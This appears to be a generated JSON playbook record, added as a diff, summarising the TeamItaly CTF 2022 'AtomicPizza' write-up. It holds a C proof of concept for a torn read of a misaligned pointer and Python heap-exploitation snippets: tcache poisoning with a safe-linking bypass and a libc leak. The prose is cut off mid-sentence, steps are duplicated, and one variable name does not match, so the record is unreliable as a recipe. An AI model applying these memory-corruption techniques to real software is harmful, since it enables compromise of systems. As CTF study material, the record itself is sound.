@@ -1,0 +1,224 @@
+{
+  "id": "teamitaly-teamitalyctf-2022-8ce88c9fb01a",
+  "technique_id": "TECH-EE876164AF1C377E",
+  "name": "TeamItaly CTF 2022",
+  "category": "reverse",
+  "schema_category": "reverse_engineering",
+  "subcategory": "decompilation",
+  "platform": "TeamItalyCTF 2022",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "The binary is a simple application that lets you create a pizza: you can create / modify / eat (delete) / look at slices. There is an option to select your favorite slice, but it just randomly select a slice and once selected, you can look at it and modify it. The reversing part is a bit tricky if you use the wrong decompiler: because the assert_fail function takes a vararg, some decompilers don't understand what's happening and thinks that that function will never return, thus truncating the functions calling it. I found out that Ghidra and Ida 7.5 works really bad, while Binary ninja and Ida 7.7 works fine, with Ida 7.7 getting an almost source code match. The \"normal slice\" 's functions looks fine, they handle the slices with exaustive checks and a bit of trolling if you do something wrong (such as asking for a too big topping or answering neither 'y' nor 'n' to a 'y/n' question). The",
+  "concept": "The vulnerability is a data race in the select_favorite_slice and pizza_spinner functions. There are two global variables: the first one is stripped and keeps getting changed in a while loop over the existing slices, while the second one, favorite_slice, is assigned to the first one while the first one is still \"spinning\". The problem is that the stripped variable is located at 0x...f, so it is not naturally aligned, in particular, the first byte of the pointer is in one QWORD and the other 7 bytes in the successive one. This makes the mov instruction on that address, non atomic and if it happens that the two QWORDs crosses a cache-line, you would have enough time to read a half assigned val",
+  "objective": "Reproduce the documented solution for TeamItaly CTF 2022 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Vulnerability",
+    "Exploit",
+    "Exploit (command 2)",
+    "Exploit (command 3)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "TeamItaly/TeamItalyCTF-2022",
+    "url": "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/AtomicPizza/README.md",
+    "author": "TeamItaly",
+    "license": "not stated",
+    "path": "AtomicPizza/README.md",
+    "commit": "56f6d1c2a951132080269782c451692150518d44",
+    "retrieved_at": "2026-11-26T15:56:26.977654+00:00",
+    "content_sha256": "94141a492e9f0313775f632c12422161cc2e02708602b70c196a46064b729308",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "2a49e78cd20eec44fc278f6896c7e2e43f1eccdd59d5969049ddced13c47e166",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 3,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/AtomicPizza/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/AtomicPizza/README.md"
+  ],
+  "source_repository": "TeamItaly/TeamItalyCTF-2022",
+  "author": "TeamItaly",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:56:26.977703+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "TeamItaly CTF 2022",
+      "decompilation",
+      "TeamItalyCTF 2022"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "vulnerability",
+      "phase": "analysis",
+      "title": "Vulnerability",
+      "action": "The vulnerability is a data race in the select_favorite_slice and pizza_spinner functions. There are two global variables: the first one is stripped and keeps getting changed in a while loop over the existing slices, while the second one, favorite_slice, is assigned to the first one while the first one is still \"spinning\". The problem is that the stripped variable is located at 0x...f, so it is not naturally aligned, in particular, the first byte of the pointer is in one QWORD and the other 7 by",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#pragma pack(1)  // Otherwise the compiler would add one byte of padding after `pad`\nstruct foo {\n    char pad[7];\n    __uint64_t val;  // This is at 0x...f\n} shared;\n\nvoid* shuffle(void* args) {\n    __uint8_t turn = 0;\n    while (1) {\n        if (turn) shared.val = 0x4141414141414141ULL;\n        else      shared.val = 0x4242424242424242ULL;\n        turn ^= 1;\n    }\n    return NULL;\n}\n\nint main () {\n    pthread_t th;\n    shared.val = 0x4141414141414141ULL;\n    size_t attempts = 0;\n\n    pthread_create(&th, NULL, shuffle, NULL);\n    while (1) {\n        attempts++;\n        usleep(1000);\n        // With usleep it takes less than 1000 attempts, without it, about 1000000\n        // I guess this happens because it leaves some time for the caches to cool down\n        __uint64_t extracted = shared.val;\n        if (extracted != 0x4141414141414141ULL && extracted != 0x4242424242424242ULL) {\n            printf(\"Taken %ld attempts\\n\", attempts);\n            printf(\"%#018lx\\n\", extracted);\n            break;\n        }\n    }\n\n    pthread_cancel(th);\n    return 0;\n}\n\n// $ gcc -o poc -pthread poc.c\n// $ ./poc\n// Taken 127 attempts\n// 0x4141414141414142",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "For each arbitrary allocation we need two chunks: one to overwrite the tcache forward pointer and another one to increment the tcache entry counter otherwise the corrupted pointer would be ignored. So, for the first part we need a total of 7 slices: the first and last will have the right addresses to perform the data race the second and third are for one arbitrary allocation the fourth and fifth for the second one the sixth is a big slice that will go in the unsorted bins and leak the libc The f",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "fake_slice1 = p16(0x1000) + b\"CHECK\"\ncreate_slice(1, b\"A\" * (0x10 - 2) + fake_slice, 0x18 - 3) # 0x20 chunk\ncreate_slice(2, b\"AAAA\", 0x28 - 3) # 0x30 chunk\ncreate_slice(3, b\"AAAA\", 0x28 - 3)\ncreate_slice(4, b\"AAAA\", 0x38 - 3) # 0x40 chunk\ncreate_slice(5, b\"AAAA\", 0x38 - 3)\ncreate_slice(6, b\"AAAA\", 0x500 - 3)\ncreate_slice(7, b\"AAAA\", 0x18 - 3)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-2",
+      "phase": "exploitation",
+      "title": "Exploit (command 2)",
+      "action": "For each arbitrary allocation we need two chunks: one to overwrite the tcache forward pointer and another one to increment the tcache entry counter otherwise the corrupted pointer would be ignored. So, for the first part we need a total of 7 slices: the first and last will have the right addresses to perform the data race the second and third are for one arbitrary allocation the fourth and fifth for the second one the sixth is a big slice that will go in the unsorted bins and leak the libc The f",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "eat_slice(2)\neat_slice(3)\neat_slice(4)\neat_slice(5)\neat_slice(6)\nleak = b\"\"\nwhile not leak.startswith(b\"CHECK\"):\n    leak = spin_pizza()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-3",
+      "phase": "exploitation",
+      "title": "Exploit (command 3)",
+      "action": "For each arbitrary allocation we need two chunks: one to overwrite the tcache forward pointer and another one to increment the tcache entry counter otherwise the corrupted pointer would be ignored. So, for the first part we need a total of 7 slices: the first and last will have the right addresses to perform the data race the second and third are for one arbitrary allocation the fourth and fifth for the second one the sixth is a big slice that will go in the unsorted bins and leak the libc The f",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "fake_slice1 = heap_base + 0x2b0\nchunk3 = heap_base + 0x2f0\nchunk5 = heap_base + 0x360\n\nfuture_arbitrary_alloc = heap_base + 0x510\ntarget_allocation = libc.symbols[\"environ\"] - 0x30\n\npayload  = b\"A\" * (chunk3 - fake_slice1 - 0x8 - 2)\npayload += p64(0x31)  # Chunk size\npayload += p64((chunk3 >> 12) ^ target_allocation)  # Target allocation with safe linking\npayload  = payload.ljust(chunk5 - fake_slice1 - 0x8 - 2, b\"A\")\npayload += p64(0x41)\npayload += p64((chunk5 >> 12) ^ future_arbitrary_alloc)\nedit_favorite_slice(payload, 0x1000 - 1)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "vulnerability",
+      "phase": "analysis",
+      "title": "Vulnerability",
+      "action": "The vulnerability is a data race in the select_favorite_slice and pizza_spinner functions. There are two global variables: the first one is stripped and keeps getting changed in a while loop over the existing slices, while the second one, favorite_slice, is assigned to the first one while the first one is still \"spinning\". The problem is that the stripped variable is located at 0x...f, so it is not naturally aligned, in particular, the first byte of the pointer is in one QWORD and the other 7 by",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#pragma pack(1)  // Otherwise the compiler would add one byte of padding after `pad`\nstruct foo {\n    char pad[7];\n    __uint64_t val;  // This is at 0x...f\n} shared;\n\nvoid* shuffle(void* args) {\n    __uint8_t turn = 0;\n    while (1) {\n        if (turn) shared.val = 0x4141414141414141ULL;\n        else      shared.val = 0x4242424242424242ULL;\n        turn ^= 1;\n    }\n    return NULL;\n}\n\nint main () {\n    pthread_t th;\n    shared.val = 0x4141414141414141ULL;\n    size_t attempts = 0;\n\n    pthread_create(&th, NULL, shuffle, NULL);\n    while (1) {\n        attempts++;\n        usleep(1000);\n        // With usleep it takes less than 1000 attempts, without it, about 1000000\n        // I guess this happens because it leaves some time for the caches to cool down\n        __uint64_t extracted = shared.val;\n        if (extracted != 0x4141414141414141ULL && extracted != 0x4242424242424242ULL) {\n            printf(\"Taken %ld attempts\\n\", attempts);\n            printf(\"%#018lx\\n\", extracted);\n            break;\n        }\n    }\n\n    pthread_cancel(th);\n    return 0;\n}\n\n// $ gcc -o poc -pthread poc.c\n// $ ./poc\n// Taken 127 attempts\n// 0x4141414141414142",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "For each arbitrary allocation we need two chunks: one to overwrite the tcache forward pointer and another one to increment the tcache entry counter otherwise the corrupted pointer would be ignored. So, for the first part we need a total of 7 slices: the first and last will have the right addresses to perform the data race the second and third are for one arbitrary allocation the fourth and fifth for the second one the sixth is a big slice that will go in the unsorted bins and leak the libc The f",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "fake_slice1 = p16(0x1000) + b\"CHECK\"\ncreate_slice(1, b\"A\" * (0x10 - 2) + fake_slice, 0x18 - 3) # 0x20 chunk\ncreate_slice(2, b\"AAAA\", 0x28 - 3) # 0x30 chunk\ncreate_slice(3, b\"AAAA\", 0x28 - 3)\ncreate_slice(4, b\"AAAA\", 0x38 - 3) # 0x40 chunk\ncreate_slice(5, b\"AAAA\", 0x38 - 3)\ncreate_slice(6, b\"AAAA\", 0x500 - 3)\ncreate_slice(7, b\"AAAA\", 0x18 - 3)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-2",
+      "phase": "exploitation",
+      "title": "Exploit (command 2)",
+      "action": "For each arbitrary allocation we need two chunks: one to overwrite the tcache forward pointer and another one to increment the tcache entry counter otherwise the corrupted pointer would be ignored. So, for the first part we need a total of 7 slices: the first and last will have the right addresses to perform the data race the second and third are for one arbitrary allocation the fourth and fifth for the second one the sixth is a big slice that will go in the unsorted bins and leak the libc The f",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "eat_slice(2)\neat_slice(3)\neat_slice(4)\neat_slice(5)\neat_slice(6)\nleak = b\"\"\nwhile not leak.startswith(b\"CHECK\"):\n    leak = spin_pizza()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-3",
+      "phase": "exploitation",
+      "title": "Exploit (command 3)",
+      "action": "For each arbitrary allocation we need two chunks: one to overwrite the tcache forward pointer and another one to increment the tcache entry counter otherwise the corrupted pointer would be ignored. So, for the first part we need a total of 7 slices: the first and last will have the right addresses to perform the data race the second and third are for one arbitrary allocation the fourth and fifth for the second one the sixth is a big slice that will go in the unsorted bins and leak the libc The f",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "fake_slice1 = heap_base + 0x2b0\nchunk3 = heap_base + 0x2f0\nchunk5 = heap_base + 0x360\n\nfuture_arbitrary_alloc = heap_base + 0x510\ntarget_allocation = libc.symbols[\"environ\"] - 0x30\n\npayload  = b\"A\" * (chunk3 - fake_slice1 - 0x8 - 2)\npayload += p64(0x31)  # Chunk size\npayload += p64((chunk3 >> 12) ^ target_allocation)  # Target allocation with safe linking\npayload  = payload.ljust(chunk5 - fake_slice1 - 0x8 - 2, b\"A\")\npayload += p64(0x41)\npayload += p64((chunk5 >> 12) ^ future_arbitrary_alloc)\nedit_favorite_slice(payload, 0x1000 - 1)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:56:28.493130+00:00",
+  "updated_at": "2026-11-26T15:56:28.493147+00:00"
+}
